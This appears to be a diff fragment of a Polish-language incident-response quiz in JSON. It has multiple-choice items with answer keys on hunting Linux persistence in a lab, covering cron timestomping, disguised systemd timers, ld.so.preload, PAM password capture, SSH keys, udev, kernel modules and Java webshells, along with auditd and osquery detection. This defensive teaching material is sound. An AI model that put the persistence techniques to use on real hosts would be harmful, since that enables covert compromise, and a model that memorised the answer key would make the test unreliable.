+        "A": "Porównanie z artefaktem, logi dostępu",
+        "B": "systemctl list-timers, dpkg -S",
+        "C": "dpkg -S (brak właściciela), stat (ctime)",
+        "D": "Fingerprint, logowania tym kluczem (auth.log)"
+      },
+      "correct": "A",
+      "explanation": "Zacznij od wskazanego punktu przepływu. Java.",
+      "code": "Plik spoza artefaktu wdrożenia."
+    },
+    {
+      "question": "Nowy .jsp w katalogu aplikacji Tomcata — jakie kryterium odbioru odpowiada problemowi?",
+      "options": {
+        "A": "Usunięcie, blokada adresu, reguła auditd na /etc/cron.d",
+        "B": "Usunięcie, wdrożenie z potoku, FIM",
+        "C": "Usunięcie, PermitRootLogin no, inwentarz kluczy",
+        "D": "Usunięcie jednostki, timera i dowiązania"
+      },
+      "correct": "B",
+      "explanation": "Sprawdzenie powinno obejmować także przypadek negatywny. Java.",
+      "code": "Plik spoza artefaktu wdrożenia."
+    },
+    {
+      "question": "Zadanie Quartz w bazie aplikacji — jaki wniosek wynika z obserwacji?",
+      "options": {
+        "A": "Trwałość przez cron z timestompingiem",
+        "B": "Trwałość w schedulerze aplikacji",
+        "C": "Trwałość przez systemd udającą komponent systemu",
+        "D": "Trwałość przez klucz SSH"
+      },
+      "correct": "B",
+      "explanation": "Java.",
+      "code": "Nowe zadanie uruchamia polecenie co godzinę."
+    },
+    {
+      "question": "Zadanie Quartz w bazie aplikacji — jakie sprawdzenie najlepiej rozróżni przyczyny?",
+      "options": {
+        "A": "Fingerprint, logowania tym kluczem (auth.log)",
+        "B": "dpkg -S (brak właściciela), stat (ctime)",
+        "C": "systemctl list-timers, dpkg -S",
+        "D": "Tabele QRTZ_*, audyt aplikacji"
+      },
+      "correct": "D",
+      "explanation": "Zacznij od wskazanego punktu przepływu. Java.",
+      "code": "Nowe zadanie uruchamia polecenie co godzinę."
+    },
+    {
+      "question": "Zadanie Quartz w bazie aplikacji — jakie kryterium odbioru odpowiada problemowi?",
+      "options": {
+        "A": "Usunięcie, kontrola dostępu do panelu",
+        "B": "Usunięcie jednostki, timera i dowiązania",
+        "C": "Usunięcie, blokada adresu, reguła auditd na /etc/cron.d",
+        "D": "Usunięcie, PermitRootLogin no, inwentarz kluczy"
+      },
+      "correct": "A",
+      "explanation": "Sprawdzenie powinno obejmować także przypadek negatywny. Java.",
+      "code": "Nowe zadanie uruchamia polecenie co godzinę."
+    },
+    {
+      "question": "Reguła udev z RUN+= — jaki wniosek wynika z obserwacji?",
+      "options": {
+        "A": "Trwałość przez systemd udającą komponent systemu",
+        "B": "Trwałość przez cron z timestompingiem",
+        "C": "Trwałość przez udev",
+        "D": "Trwałość przez klucz SSH"
+      },
+      "correct": "C",
+      "explanation": "udev.",
+      "code": "Skrypt uruchamiany przy podłączeniu urządzenia."
+    },
+    {
+      "question": "Reguła udev z RUN+= — jakie sprawdzenie najlepiej rozróżni przyczyny?",
+      "options": {
+        "A": "dpkg -S (brak właściciela), stat (ctime)",
+        "B": "Fingerprint, logowania tym kluczem (auth.log)",
+        "C": "systemctl list-timers, dpkg -S",
+        "D": "/etc/udev/rules.d, dpkg -S"
+      },
+      "correct": "D",
+      "explanation": "Zacznij od wskazanego punktu przepływu. udev.",
+      "code": "Skrypt uruchamiany przy podłączeniu urządzenia."
+    },
+    {
+      "question": "Reguła udev z RUN+= — jakie kryterium odbioru odpowiada problemowi?",
+      "options": {
+        "A": "Usunięcie, blokada adresu, reguła auditd na /etc/cron.d",
+        "B": "Usunięcie, FIM",
+        "C": "Usunięcie jednostki, timera i dowiązania",
+        "D": "Usunięcie, PermitRootLogin no, inwentarz kluczy"
+      },
+      "correct": "B",
+      "explanation": "Sprawdzenie powinno obejmować także przypadek negatywny. udev.",
+      "code": "Skrypt uruchamiany przy podłączeniu urządzenia."
+    },
+    {
+      "question": "Moduł w /etc/modules-load.d — jaki wniosek wynika z obserwacji?",
+      "options": {
+        "A": "Trwałość/rootkit w jądrze",
+        "B": "Trwałość przez systemd udającą komponent systemu",
+        "C": "Trwałość przez klucz SSH",
+        "D": "Trwałość przez cron z timestompingiem"
+      },
+      "correct": "A",
+      "explanation": "Jądro.",
+      "code": "Nieznany moduł jądra ładowany przy starcie."
+    },
+    {
+      "question": "Moduł w /etc/modules-load.d — jakie sprawdzenie najlepiej rozróżni przyczyny?",
+      "options": {
+        "A": "dpkg -S (brak właściciela), stat (ctime)",
+        "B": "systemctl list-timers, dpkg -S",
+        "C": "lsmod, modinfo, podpis modułu",
+        "D": "Fingerprint, logowania tym kluczem (auth.log)"
+      },
+      "correct": "C",
+      "explanation": "Zacznij od wskazanego punktu przepływu. Jądro.",
+      "code": "Nieznany moduł jądra ładowany przy starcie."
+    },
+    {
+      "question": "Moduł w /etc/modules-load.d — jakie kryterium odbioru odpowiada problemowi?",
+      "options": {
+        "A": "Odbudowa, Secure Boot z podpisami modułów",
+        "B": "Usunięcie jednostki, timera i dowiązania",
+        "C": "Usunięcie, blokada adresu, reguła auditd na /etc/cron.d",
+        "D": "Usunięcie, PermitRootLogin no, inwentarz kluczy"
+      },
+      "correct": "A",
+      "explanation": "Sprawdzenie powinno obejmować także przypadek negatywny. Jądro.",
+      "code": "Nieznany moduł jądra ładowany przy starcie."
+    },
+    {
+      "question": "Po sprzątaniu atakujący loguje się hasłem deploy — jaki wniosek wynika z obserwacji?",
+      "options": {
+        "A": "Trwałość przez systemd udającą komponent systemu",
+        "B": "Hasła przechwycone (PAM) lub znane",
+        "C": "Trwałość przez klucz SSH",
+        "D": "Trwałość przez cron z timestompingiem"
+      },
+      "correct": "B",
+      "explanation": "Pułapki.",
+      "code": "Hasło nie zmienione po incydencie."
+    },
+    {
+      "question": "Po sprzątaniu atakujący loguje się hasłem deploy — jakie sprawdzenie najlepiej rozróżni przyczyny?",
+      "options": {
+        "A": "systemctl list-timers, dpkg -S",
+        "B": "dpkg -S (brak właściciela), stat (ctime)",
+        "C": "Rotacja nie wykonana",
+        "D": "Fingerprint, logowania tym kluczem (auth.log)"
+      },
+      "correct": "C",
+      "explanation": "Zacznij od wskazanego punktu przepływu. Pułapki.",
+      "code": "Hasło nie zmienione po incydencie."
+    },
+    {
+      "question": "Po sprzątaniu atakujący loguje się hasłem deploy — jakie kryterium odbioru odpowiada problemowi?",
+      "options": {
+        "A": "Usunięcie jednostki, timera i dowiązania",
+        "B": "Usunięcie, PermitRootLogin no, inwentarz kluczy",
+        "C": "Usunięcie, blokada adresu, reguła auditd na /etc/cron.d",
+        "D": "Rotacja haseł i kluczy po każdym incydencie"
+      },
+      "correct": "D",
+      "explanation": "Sprawdzenie powinno obejmować także przypadek negatywny. Pułapki.",
+      "code": "Hasło nie zmienione po incydencie."
+    },
+    {
+      "question": "Który plik powoduje załadowanie biblioteki do każdego procesu?",
+      "options": {
+        "A": "/etc/ld.so.cache",
+        "B": "/etc/hosts",
+        "C": "/etc/ld.so.preload",
+        "D": "/etc/fstab"
+      },
+      "correct": "C",
+      "explanation": "Preload."
+    },
+    {
+      "question": "Która technika MITRE to modyfikacja PAM?",
+      "options": {
+        "A": "T1053.003",
+        "B": "T1556.003",
+        "C": "T1574.006",
+        "D": "T1098.004"
+      },
+      "correct": "B",
+      "explanation": "MITRE."
+    },
+    {
+      "question": "Która technika MITRE to cron?",
+      "options": {
+        "A": "T1543.002",
+        "B": "T1037",
+        "C": "T1556.003",
+        "D": "T1053.003"
+      },
+      "correct": "D",
+      "explanation": "MITRE."
+    },
+    {
+      "question": "Która technika MITRE to klucze SSH?",
+      "options": {
+        "A": "T1098.004",
+        "B": "T1546.004",
+        "C": "T1547.006",
+        "D": "T1053.003"
+      },
+      "correct": "A",
+      "explanation": "MITRE."
+    },
+    {
+      "question": "Co pokazuje dpkg -S plik?",
+      "options": {
+        "A": "Do którego pakietu należy plik",
+        "B": "Listę usług",
+        "C": "Hasła",
+        "D": "Zmienione pliki"
+      },
+      "correct": "A",
+      "explanation": "dpkg."
+    },
+    {
+      "question": "Co pokazuje dpkg --verify?",
+      "options": {
+        "A": "Otwarte porty",
+        "B": "Pakiety do aktualizacji",
+        "C": "Logi",
+        "D": "Zmienione pliki pakietów"
+      },
+      "correct": "D",
+      "explanation": "dpkg."
+    },
+    {
+      "question": "Którego znacznika czasu nie cofnie touch -d?",
+      "options": {
+        "A": "mtime",
+        "B": "ctime",
+        "C": "żadnego",
+        "D": "atime"
+      },
+      "correct": "B",
+      "explanation": "Timestomping."
+    },
+    {
+      "question": "Ile mechanizmów trwałości zostawił atakujący w labie?",
+      "options": {
+        "A": "7",
+        "B": "10",
+        "C": "8",
+        "D": "9"
+      },
+      "correct": "C",
+      "explanation": "Lab."
+    },
+    {
+      "question": "Ile razy załadowała się biblioteka z ld.so.preload?",
+      "options": {
+        "A": "83",
+        "B": "81",
+        "C": "84",
+        "D": "82"
+      },
+      "correct": "D",
+      "explanation": "Lab."
+    },
+    {
+      "question": "Ile fałszywych alarmów dało polowanie bez bazy?",
+      "options": {
+        "A": "16",
+        "B": "13",
+        "C": "14",
+        "D": "15"
+      },
+      "correct": "C",
+      "explanation": "Lab."
+    },
+    {
+      "question": "Ile powiązanych artefaktów znalazło polowanie z bazą?",
+      "options": {
+        "A": "4",
+        "B": "3",
+        "C": "6",
+        "D": "5"
+      },
+      "correct": "A",
+      "explanation": "Lab."
+    },
+    {
+      "question": "Co trzeba usunąć najpierw?",
+      "options": {
+        "A": "Cron",
+        "B": "ld.so.preload i bibliotekę",
+        "C": "MOTD",
+        "D": "Klucz SSH"
+      },
+      "correct": "B",
+      "explanation": "Kolejność."
+    },
+    {
+      "question": "Co zrobić po usunięciu wpisu pam_exec expose_authtok?",
+      "options": {
+        "A": "Usunąć logi",
+        "B": "Restart sshd",
+        "C": "Nic",
+        "D": "Zmienić hasła wszystkich logujących się"
+      },
+      "correct": "D",
+      "explanation": "PAM."
+    },
+    {
+      "question": "Gdzie są dowiązania włączające timery systemd?",
+      "options": {
+        "A": "/etc/cron.d",
+        "B": "/etc/hosts",
+        "C": "*.wants (np. timers.target.wants)",
+        "D": "/var/log"
+      },
+      "correct": "C",
+      "explanation": "systemd."
+    },
+    {
+      "question": "Co uruchamia APT::Update::Pre-Invoke?",
+      "options": {
+        "A": "Polecenie przy logowaniu",
+        "B": "Polecenie przed każdym apt-get update",
+        "C": "Usługę sieciową",
+        "D": "Nic"
+      },
+      "correct": "B",
+      "explanation": "APT."
+    },
+    {
+      "question": "Kiedy wykonują się skrypty /etc/update-motd.d?",
+      "options": {
+        "A": "Przy logowaniu (SSH)",
+        "B": "Co minutę",
+        "C": "Nigdy",
+        "D": "Przy restarcie sieci"
+      },
+      "correct": "A",
+      "explanation": "MOTD."
+    },
+    {
+      "question": "Do czego służy inwentarz zmian w polowaniu?",
+      "options": {
+        "A": "Backup",
+        "B": "Logowanie",
+        "C": "Odróżnienie legalnych zmian od trwałości",
+        "D": "Szyfrowanie"
+      },
+      "correct": "C",
+      "explanation": "Inwentarz."
+    },
+    {
+      "question": "Jak wykryć agenta JVM dodanego przez atakującego?",
+      "options": {
+        "A": "JAVA_TOOL_OPTIONS / -javaagent w środowisku procesu",
+        "B": "Nie da się",
+        "C": "Po rozmiarze sterty",
+        "D": "Po liczbie wątków"
+      },
+      "correct": "A",
+      "explanation": "Java."
+    },
+    {
+      "question": "Kiedy odbudować serwer zamiast czyścić?",
+      "options": {
+        "A": "Tylko w piątek",
+        "B": "Gdy utracono zaufanie (rootkit, brak bazy)",
+        "C": "Nigdy",
+        "D": "Zawsze po alercie"
+      },
+      "correct": "B",
+      "explanation": "IR."
+    },
+    {
+      "question": "Które narzędzia dają ciągłe wykrywanie zmian w miejscach trwałości?",
+      "options": {
+        "A": "top",
+        "B": "ping",
+        "C": "ls i cat",
+        "D": "auditd, FIM, Falco, osquery"
+      },
+      "correct": "D",
+      "explanation": "Detekcja."
+    },
+    {
+      "question": "Ile mechanizmów było w labie?",
+      "options": {
+        "A": "7",
+        "B": "9",
+        "C": "8",
+        "D": "10"
+      },
+      "correct": "C",
+      "explanation": "Lab.",
+      "code": "Wynik polowania z bazą:\nNOWY      T1053.003  /etc/cron.d/apt-compat-check  [timestomp]\nNOWY      T1543.002  /etc/systemd/system/dbus-org.freedesktop.update.timer  [timestomp]\nNOWY      T1543.002  /etc/systemd/system/dbus-org.freedesktop.update.service  [timestomp]\nNOWY      T1543.002  /etc/systemd/system/timers.target.wants/dbus-org.freedesktop.update.timer\nNOWY      T1098.004  /root/.ssh/authorized_keys\nZMIENIONY T1546.004  /home/deploy/.bashrc\nNOWY      T1574.006  /etc/ld.so.preload\nZMIENIONY T1556.003  /etc/pam.d/common-auth\nNOWY      T1037      /etc/update-motd.d/99-sysinfo\nNOWY      T1546.016  /etc/apt/apt.conf.d/99periodic-check  [timestomp]\nNOWY      T1564.001  /usr/local/sbin/.pwlog\nNOWY      T1564.001  /usr/local/sbin/.upd\nPogrupuj znaleziska w mechanizmy (mechanizm + jego ładunki/elementy) i ułóż plan usunięcia w odpowiedniej kolejności."
+    },
+    {
+      "question": "Co usunąć razem z jednostką .service?",
+      "options": {
+        "A": "Nic więcej",
+        "B": "Tylko log",
+        "C": "Pakiet systemd",
+        "D": "Timer i dowiązanie w *.wants"
+      },
+      "correct": "D",
+      "explanation": "systemd.",
+      "code": "Wynik polowania z bazą:\nNOWY      T1053.003  /etc/cron.d/apt-compat-check  [timestomp]\nNOWY      T1543.002  /etc/systemd/system/dbus-org.freedesktop.update.timer  [timestomp]\nNOWY      T1543.002  /etc/systemd/system/dbus-org.freedesktop.update.service  [timestomp]\nNOWY      T1543.002  /etc/systemd/system/timers.target.wants/dbus-org.freedesktop.update.timer\nNOWY      T1098.004  /root/.ssh/authorized_keys\nZMIENIONY T1546.004  /home/deploy/.bashrc\nNOWY      T1574.006  /etc/ld.so.preload\nZMIENIONY T1556.003  /etc/pam.d/common-auth\nNOWY      T1037      /etc/update-motd.d/99-sysinfo\nNOWY      T1546.016  /etc/apt/apt.conf.d/99periodic-check  [timestomp]\nNOWY      T1564.001  /usr/local/sbin/.pwlog\nNOWY      T1564.001  /usr/local/sbin/.upd\nPogrupuj znaleziska w mechanizmy (mechanizm + jego ładunki/elementy) i ułóż plan usunięcia w odpowiedniej kolejności."
+    },
+    {
+      "question": "Który czas pokazuje faktyczną zmianę?",
+      "options": {
+        "A": "ctime",
+        "B": "czas w nazwie pliku",
+        "C": "mtime",
+        "D": "atime"
+      },
+      "correct": "A",
+      "explanation": "Timestomping.",
+      "code": "Plik /etc/cron.d/apt-compat-check: mtime=2025-03-14 03:12:00.000000000 +0000 ctime=2026-12-05 09:45:33.467218879 +0000. Wyjaśnij, co oznacza ta para czasów, i zaplanuj oś czasu incydentu."
+    },
+    {
+      "question": "Jak nazywa się podrabianie mtime?",
+      "options": {
+        "A": "Fuzzing",
+        "B": "Timestomping",
+        "C": "Phishing",
+        "D": "Spoofing"
+      },
+      "correct": "B",
+      "explanation": "Pojęcia.",
+      "code": "Plik /etc/cron.d/apt-compat-check: mtime=2025-03-14 03:12:00.000000000 +0000 ctime=2026-12-05 09:45:33.467218879 +0000. Wyjaśnij, co oznacza ta para czasów, i zaplanuj oś czasu incydentu."
+    },
+    {
+      "question": "Ile FP dała metoda bez bazy?",
+      "options": {
+        "A": "15",
+        "B": "16",
+        "C": "13",
+        "D": "14"
+      },
+      "correct": "D",
+      "explanation": "Lab.",
+      "code": "Porównaj polowanie z bazą i bez bazy w labie: z bazą 8/8 + 4 artefakty i 0 FP; bez bazy 8/8 i 14 FP (/etc/apt/apt.conf.d/docker-autoremove-suggests, /etc/apt/apt.conf.d/docker-clean, /etc/apt/apt.conf.d/docker-gzip-indexes, /etc/apt/apt.conf.d/docker-no-languages, /etc/profile, /etc/systemd/system/multi-user.target.wants/e2scrub_reap.service, /etc/systemd/system/timers.target.wants/apt-daily-upgrade.timer, /etc/systemd/system/timers.target.wants/apt-daily.timer …). Skąd biorą się fałszywe alarmy i jak je ograniczyć?"
+    },
+    {
+      "question": "Co najskuteczniej eliminuje FP?",
+      "options": {
+        "A": "Baza (FIM) od pierwszego dnia",
+        "B": "Restart serwera",
+        "C": "Wyłączenie dpkg",
+        "D": "Więcej regexów"
+      },
+      "correct": "A",
+      "explanation": "Baza.",
+      "code": "Porównaj polowanie z bazą i bez bazy w labie: z bazą 8/8 + 4 artefakty i 0 FP; bez bazy 8/8 i 14 FP (/etc/apt/apt.conf.d/docker-autoremove-suggests, /etc/apt/apt.conf.d/docker-clean, /etc/apt/apt.conf.d/docker-gzip-indexes, /etc/apt/apt.conf.d/docker-no-languages, /etc/profile, /etc/systemd/system/multi-user.target.wants/e2scrub_reap.service, /etc/systemd/system/timers.target.wants/apt-daily-upgrade.timer, /etc/systemd/system/timers.target.wants/apt-daily.timer …). Skąd biorą się fałszywe alarmy i jak je ograniczyć?"
+    },
+    {
+      "question": "Kiedy wykonuje się konstruktor biblioteki?",
+      "options": {
+        "A": "Raz dziennie",
+        "B": "Przy logowaniu SSH",
+        "C": "Przed main każdego procesu dynamicznego",
+        "D": "Przy restarcie"
+      },
+      "correct": "C",
+      "explanation": "Preload.",
+      "code": "Biblioteka z /etc/ld.so.preload załadowała się 82 razy w trakcie scenariusza. Wyjaśnij mechanizm, ryzyko dla obrońcy i jak bezpiecznie badać taki host."
+    },
+    {
+      "question": "Jak bezpiecznie badać host z preload?",
+      "options": {
+        "A": "ls i ps z hosta",
+        "B": "Statyczne narzędzia lub analiza offline",
+        "C": "Usunąć logi",
+        "D": "Restart w trybie normalnym"
+      },
+      "correct": "B",
+      "explanation": "IR.",
+      "code": "Biblioteka z /etc/ld.so.preload załadowała się 82 razy w trakcie scenariusza. Wyjaśnij mechanizm, ryzyko dla obrońcy i jak bezpiecznie badać taki host."
+    },
+    {
+      "question": "Jaki klucz nadać zmianie /etc/ld.so.preload?",
+      "options": {
+        "A": "Brak klucza",
+        "B": "info",
+        "C": "debug",
+        "D": "Osobny (np. preload) — wysoka ważność"
+      },
+      "correct": "D",
+      "explanation": "auditd.",
+      "code": "Napisz reguły auditd wykrywające zakładanie mechanizmów trwałości z labu (co najmniej 6 miejsc)."
+    },
+    {
+      "question": "Co odróżnia legalną zmianę od trwałości?",
+      "options": {
+        "A": "Ticket/inwentarz i okno wdrożenia",
+        "B": "Nazwa pliku",
+        "C": "Rozmiar",
+        "D": "Rozszerzenie"
+      },
+      "correct": "A",
+      "explanation": "Inwentarz.",
+      "code": "Napisz reguły auditd wykrywające zakładanie mechanizmów trwałości z labu (co najmniej 6 miejsc)."
+    },
+    {
+      "question": "Których haseł dotyczy rotacja?",
+      "options": {
+        "A": "Tylko deploy",
+        "B": "Żadnych",
+        "C": "Wszystkich kont logujących się od czasu zmiany",
+        "D": "Tylko root"
+      },
+      "correct": "C",
+      "explanation": "PAM.",
+      "code": "Pam_exec z expose_authtok działał od nieznanego czasu. Jakie działania naprawcze poza usunięciem wpisu są konieczne?"
+    },
+    {
+      "question": "Jak przywrócić plik PAM?",
+      "options": {
+        "A": "Usunięcie pliku",
+        "B": "Z pakietu/bazy (pam-auth-update)",
+        "C": "Ręczna edycja na oko",
+        "D": "Nic"
+      },
+      "correct": "B",
+      "explanation": "Przywracanie.",
+      "code": "Pam_exec z expose_authtok działał od nieznanego czasu. Jakie działania naprawcze poza usunięciem wpisu są konieczne?"
+    },
+    {
+      "question": "Która tabela osquery pokazuje zmienne środowiska procesów?",
+      "options": {
+        "A": "users",
+        "B": "mounts",
+        "C": "process_envs",
+        "D": "crontab"
+      },
+      "correct": "C",
+      "explanation": "osquery.",
+      "code": "Zaprojektuj zapytania osquery do ciągłego polowania na trwałość z labu."
+    },
+    {
+      "question": "Jaki warunek wykrywa timestomping?",
+      "options": {
+        "A": "uid = 0",
+        "B": "size > 0",
+        "C": "mtime > ctime",
+        "D": "ctime - mtime > 1 dzień"
+      },
+      "correct": "D",
+      "explanation": "osquery.",
+      "code": "Zaprojektuj zapytania osquery do ciągłego polowania na trwałość z labu."
+    },
+    {
+      "question": "Jak wykryć agenta JVM?",
+      "options": {
+        "A": "Po porcie HTTP",
+        "B": "process_envs / jednostka z -javaagent",
+        "C": "Po rozmiarze JAR",
+        "D": "Po logach GC"
+      },
+      "correct": "B",
+      "explanation": "Java.",
+      "code": "Na serwerze z aplikacją Spring Boot wymień 5 miejsc trwałości specyficznych dla Javy i sposób wykrycia każdego."
+    },
+    {
+      "question": "Co eliminuje trwałość w systemie plików aplikacji?",
+      "options": {
+        "A": "Niezmienny obraz i wdrożenia z potoku",
+        "B": "Logi debug",
+        "C": "Ręczne poprawki",
+        "D": "Więcej RAM"
+      },
+      "correct": "A",
+      "explanation": "Architektura.",
+      "code": "Na serwerze z aplikacją Spring Boot wymień 5 miejsc trwałości specyficznych dla Javy i sposób wykrycia każdego."
+    },
+    {
+      "question": "Co przesądza o odbudowie?",
+      "options": {
+        "A": "Liczba użytkowników",
+        "B": "Wersja Javy",
+        "C": "Pora dnia",
+        "D": "Utrata zaufania do narzędzi systemu (rootkit/preload)"
+      },
+      "correct": "D",
+      "explanation": "IR.",
+      "code": "Kiedy czyścić serwer, a kiedy go odbudować? Zastosuj kryteria do labu."
+    },
+    {
+      "question": "Co ułatwia odbudowę?",
+      "options": {
+        "A": "Brak dokumentacji",
+        "B": "Infrastruktura jako kod i obrazy",
+        "C": "Ręczne konfiguracje",
+        "D": "Brak kopii"
+      },
+      "correct": "B",
+      "explanation": "Architektura.",
+      "code": "Kiedy czyścić serwer, a kiedy go odbudować? Zastosuj kryteria do labu."
+    },
+    {
+      "question": "Na czym oprzeć oś czasu?",
+      "options": {
+        "A": "ctime plików i logi z kolektora",
+        "B": "mtime",
+        "C": "nazwy plików",
+        "D": "rozmiary"
+      },
+      "correct": "A",
+      "explanation": "Raport.",
+      "code": "Przygotuj raport z polowania (5 sekcji) dla zespołu i kierownictwa na podstawie labu."
+    },
+    {
+      "question": "Główna rekomendacja na przyszłość?",
+      "options": {
+        "A": "Brak zmian",
+        "B": "Więcej haseł",
+        "C": "Ciągłe wykrywanie (FIM, auditd) i inwentarz",
+        "D": "Wyłączenie SSH"
+      },
+      "correct": "C",
+      "explanation": "Raport.",
+      "code": "Przygotuj raport z polowania (5 sekcji) dla zespołu i kierownictwa na podstawie labu."
+    }
+  ]
 }
